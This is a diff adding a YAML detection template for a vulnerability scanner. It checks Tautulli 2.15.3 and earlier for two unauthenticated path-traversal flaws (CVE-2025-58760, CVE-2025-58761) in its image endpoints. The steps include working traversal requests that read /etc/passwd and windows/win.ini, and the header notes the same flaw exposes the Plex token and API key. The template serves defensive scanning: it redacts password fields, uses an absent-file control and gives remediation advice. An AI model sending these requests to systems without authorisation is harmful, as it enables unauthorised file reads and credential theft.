@@ -1,0 +1,292 @@
+# Tautulli unauthenticated path traversal in /image and pms_image_proxy —
+# CVE-2025-58760, CVE-2025-58761
+#
+# Tautulli 2.15.3 and earlier serve two image endpoints without authentication
+# (both are exempted from the login tool in webstart.py):
+#   - /image/images/<path>  (CVE-2025-58760): the path segments are joined onto
+#     data/interfaces/default/ and passed to serve_file() unchecked;
+#   - /pms_image_proxy?img=interfaces/default/images/<path>  (CVE-2025-58761):
+#     only the "interfaces/default/images" prefix is checked, then the value is
+#     joined onto data/ and served.
+# "../" segments climb out of the data directory, so any file the Tautulli
+# process can read is returned (tautulli.db, config.ini with the Plex token and
+# API key, …). 2.16.0 adds an is_subdir() check to both endpoints and returns an
+# empty reply instead.
+#
+# Detection (benign, read-only), for each endpoint independently:
+#   1. request /etc/passwd through 30 "../" segments, sent verbatim through
+#      tcp_connect (an HTTP client would resolve the "../" in the path), and
+#      match a uid-0 passwd line; if absent, request windows/win.ini and match
+#      its [fonts]/[extensions] section header (Tautulli also runs on Windows);
+#   2. control: the same request for an absent random file whose name contains
+#      both probed names must answer and carry neither signature (fail-closed);
+#   3. one finding per endpoint, carrying that endpoint's CVE.
+# The /image/images/ path is generic, so its finding also needs the
+# "Server: CherryPy" header Tautulli sends on every reply (a traversable
+# non-Tautulli server is not attributed CVE-2025-58760); the pms_image_proxy
+# path with its interfaces/default/images prefix is Tautulli-specific.
+#
+# Limits: probes run at the web root only (a Tautulli under HTTP_ROOT, e.g.
+# /tautulli/ behind a reverse proxy, is not probed, and such proxies usually
+# resolve "../" in the path anyway); on Windows the climb ends at the drive
+# Tautulli is installed on, so win.ini is only found when it is the system drive.
+# The passwd line is rebuilt with its password field (and, for a renamed uid-0
+# account, the name, gecos and home) redacted before it reaches the evidence.
+# Verified against the official tautulli/tautulli:v2.15.3 (both endpoints
+# return /etc/passwd) and v2.16.0 (both return an empty 200) images.
+#
+# Not covered: CVE-2025-58762 / CVE-2025-58763 (authenticated RCE through the
+# Script notification agent / the update command) need admin credentials and
+# a write on the target.
+#
+# Improvements over the source check: absent-file control (tarpits/honeypots),
+# each CVE attributed to the endpoint that proved it, password hash never in
+# the evidence.
+#
+# Ported from OpenVAS/Greenbone NVT 2025/tautulli/gb_tautulli_mult_vuln_sep25_active.nasl
+# (GPL-2.0-only).
+uid: eeabb9e9-116b-4cec-9d57-df001284f11d
+name: "Tautulli Unauthenticated Path Traversal in Image Endpoints (CVE-2025-58760, CVE-2025-58761)"
+description: |
+  Tests Tautulli (Plex Media Server monitoring tool, 2.15.3 and earlier) for
+  the unauthenticated path traversal in its two image endpoints. Without any
+  login, the feed requests /etc/passwd through thirty "../" segments, once in
+  the path of /image/images/ (CVE-2025-58760) and once in the img parameter of
+  /pms_image_proxy behind the accepted interfaces/default/images/ prefix
+  (CVE-2025-58761); the requests are sent verbatim so the segments reach the
+  server. A root (uid 0) passwd line in the reply, or the section header of
+  windows/win.ini for a Tautulli running on Windows, confirms that files
+  outside the application directory can be read. For each endpoint, a control
+  request for an absent random file must answer without either signature, so a
+  server that returns the same content on every request is not reported. Each
+  vulnerable endpoint gives its own finding with its own CVE; the /image
+  finding also requires the CherryPy Server header that Tautulli sends, since
+  that path alone is not specific to Tautulli. Only
+  world-readable system files are read, and the passwd password field is
+  redacted from the evidence. On a vulnerable server the same flaw exposes the
+  Tautulli database and its configuration file, which holds the Plex token and
+  the API key.
+cves: [CVE-2025-58760, CVE-2025-58761]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [tautulli, plex, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2025-58760"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2025-58761"
+  - "https://github.com/Tautulli/Tautulli/security/advisories/GHSA-8g4r-8f3f-hghp"
+  - "https://github.com/Tautulli/Tautulli/security/advisories/GHSA-pxhr-29gv-4j8v"
+  - "https://github.com/Tautulli/Tautulli/releases/tag/v2.16.0"
+  # OpenVAS/Greenbone NASL 2025/tautulli/gb_tautulli_mult_vuln_sep25_active.nasl (GPL-2.0-only)
+
+steps:
+  # ── Pre-initialise every value read later (undefined vars abort/skip) ────
+  - id: init-img-r
+    action: set_var
+    var_name: img_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-img-win-r
+    action: set_var
+    var_name: img_win_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-img-proof
+    action: set_var
+    var_name: img_proof
+    var_value: ""
+
+  - id: init-img-ctrl-r
+    action: set_var
+    var_name: img_ctrl_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-img-ctrl-hit
+    action: set_var
+    var_name: img_ctrl_hit
+    var_value: true
+
+  - id: init-prx-r
+    action: set_var
+    var_name: prx_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-prx-win-r
+    action: set_var
+    var_name: prx_win_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-prx-proof
+    action: set_var
+    var_name: prx_proof
+    var_value: ""
+
+  - id: init-prx-ctrl-r
+    action: set_var
+    var_name: prx_ctrl_r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-prx-ctrl-hit
+    action: set_var
+    var_name: prx_ctrl_hit
+    var_value: true
+
+  # ════ /image/images/ — CVE-2025-58760 ═══════════════════════════════════
+  - id: img-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /image/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: img_r
+
+  # Captures: account name, gid, home, shell of a uid-0 line; the raw reply
+  # (password hash) never becomes evidence.
+  - id: img-passwd-proof
+    action: script
+    code: |
+      let b = if type_of(img_r.banner) == "string" { img_r.banner } else { "" };
+      // The /image path is generic: only a CherryPy reply (Tautulli's server) counts.
+      if egrep(`(?i)^Server:[ \t]*CherryPy`, b) == "" { b = ""; }
+      let m = eregmatch(`(?m)(?:^|>)([A-Za-z0-9_.-]+):[^:\r\n]*:0:([01]):[^:\r\n]*:([^:\r\n]*):([^:\r\n<]*)`, b);
+      if m.len() > 4 {
+        if m[1] == "root" {
+          "root:<redacted>:0:" + m[2] + ":<redacted>:" + m[3] + ":" + m[4]
+        } else {
+          "<redacted>:<redacted>:0:" + m[2] + ":<redacted>:<redacted>:" + m[4]
+        }
+      } else { "" }
+    store_as: img_proof
+
+  - id: img-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /image/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'img_proof == ""'
+    store_as: img_win_r
+
+  - id: img-win-proof
+    action: script
+    condition: 'img_proof == ""'
+    code: |
+      let b = if type_of(img_win_r.banner) == "string" { img_win_r.banner } else { "" };
+      // The /image path is generic: only a CherryPy reply (Tautulli's server) counts.
+      if egrep(`(?i)^Server:[ \t]*CherryPy`, b) == "" { b = ""; }
+      let m = eregmatch(`(?mi)^\[(fonts|extensions|mci extensions|files)\]\r?$`, b);
+      if m.len() > 1 { "windows/win.ini section [" + m[1] + "]" } else { "" }
+    store_as: img_proof
+
+  # Control: absent random file whose name contains both probed names, so a
+  # honeypot keying a fake file on "etc/passwd" or "windows/win.ini" answers too.
+  - id: img-control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /image/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd.windows/win.ini.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'img_proof != ""'
+    store_as: img_ctrl_r
+
+  - id: img-control-check
+    action: script
+    condition: 'img_proof != ""'
+    code: |
+      if img_ctrl_r.connected == true && type_of(img_ctrl_r.banner) == "string" && img_ctrl_r.banner != "" {
+        egrep(`(?m)(?:^|>)[A-Za-z0-9_.-]+:[^:\r\n]*:0:[01]:`, img_ctrl_r.banner) != "" ||
+        egrep(`(?mi)^\[(fonts|extensions|mci extensions|files)\]\r?$`, img_ctrl_r.banner) != ""
+      } else { true }
+    store_as: img_ctrl_hit
+
+  - id: img-report
+    action: match
+    source: img_proof
+    pattern: "^((root|<redacted>):<redacted>:0:[01]:|windows/win\\.ini section )"
+    condition: "img_ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Tautulli /image Endpoint Unauthenticated Path Traversal (CVE-2025-58760)"
+        description: "An unauthenticated GET request to Tautulli's /image/images/ endpoint with \"../\" segments in the path returned a system file from outside the application directory, while the same request for an absent file did not. Any file readable by the Tautulli process can be read this way, including its database and config.ini, which holds the Plex token and the Tautulli API key."
+        remediation: "Upgrade Tautulli to 2.16.0 or later, then rotate the Tautulli API key and the Plex token, and restrict access to the Tautulli web interface to trusted networks."
+        cves: [CVE-2025-58760]
+        cvss: 7.5
+        severity: high
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET /image/images/(../ x30)<file> returned the file; control for an absent file did not ({{img_proof}})"
+
+  # ════ /pms_image_proxy?img= — CVE-2025-58761 ════════════════════════════
+  - id: prx-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /pms_image_proxy?img=interfaces/default/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: prx_r
+
+  - id: prx-passwd-proof
+    action: script
+    code: |
+      let b = if type_of(prx_r.banner) == "string" { prx_r.banner } else { "" };
+      let m = eregmatch(`(?m)(?:^|>)([A-Za-z0-9_.-]+):[^:\r\n]*:0:([01]):[^:\r\n]*:([^:\r\n]*):([^:\r\n<]*)`, b);
+      if m.len() > 4 {
+        if m[1] == "root" {
+          "root:<redacted>:0:" + m[2] + ":<redacted>:" + m[3] + ":" + m[4]
+        } else {
+          "<redacted>:<redacted>:0:" + m[2] + ":<redacted>:<redacted>:" + m[4]
+        }
+      } else { "" }
+    store_as: prx_proof
+
+  - id: prx-win
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /pms_image_proxy?img=interfaces/default/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../windows/win.ini HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'prx_proof == ""'
+    store_as: prx_win_r
+
+  - id: prx-win-proof
+    action: script
+    condition: 'prx_proof == ""'
+    code: |
+      let b = if type_of(prx_win_r.banner) == "string" { prx_win_r.banner } else { "" };
+      let m = eregmatch(`(?mi)^\[(fonts|extensions|mci extensions|files)\]\r?$`, b);
+      if m.len() > 1 { "windows/win.ini section [" + m[1] + "]" } else { "" }
+    store_as: prx_proof
+
+  - id: prx-control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /pms_image_proxy?img=interfaces/default/images/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd.windows/win.ini.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    condition: 'prx_proof != ""'
+    store_as: prx_ctrl_r
+
+  - id: prx-control-check
+    action: script
+    condition: 'prx_proof != ""'
+    code: |
+      if prx_ctrl_r.connected == true && type_of(prx_ctrl_r.banner) == "string" && prx_ctrl_r.banner != "" {
+        egrep(`(?m)(?:^|>)[A-Za-z0-9_.-]+:[^:\r\n]*:0:[01]:`, prx_ctrl_r.banner) != "" ||
+        egrep(`(?mi)^\[(fonts|extensions|mci extensions|files)\]\r?$`, prx_ctrl_r.banner) != ""
+      } else { true }
+    store_as: prx_ctrl_hit
+
+  - id: prx-report
+    action: match
+    source: prx_proof
+    pattern: "^((root|<redacted>):<redacted>:0:[01]:|windows/win\\.ini section )"
+    condition: "prx_ctrl_hit == false"
+    on_match:
+      finding:
+        title: "Tautulli pms_image_proxy Unauthenticated Path Traversal (CVE-2025-58761)"
+        description: "An unauthenticated GET request to Tautulli's /pms_image_proxy endpoint, with \"../\" segments after the accepted interfaces/default/images/ prefix of the img parameter, returned a system file from outside the application directory, while the same request for an absent file did not. Any file readable by the Tautulli process can be read this way, including its database and config.ini, which holds the Plex token and the Tautulli API key."
+        remediation: "Upgrade Tautulli to 2.16.0 or later, then rotate the Tautulli API key and the Plex token, and restrict access to the Tautulli web interface to trusted networks."
+        cves: [CVE-2025-58761]
+        cvss: 7.5
+        severity: high
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "GET /pms_image_proxy?img=interfaces/default/images/(../ x30)<file> returned the file; control for an absent file did not ({{prx_proof}})"
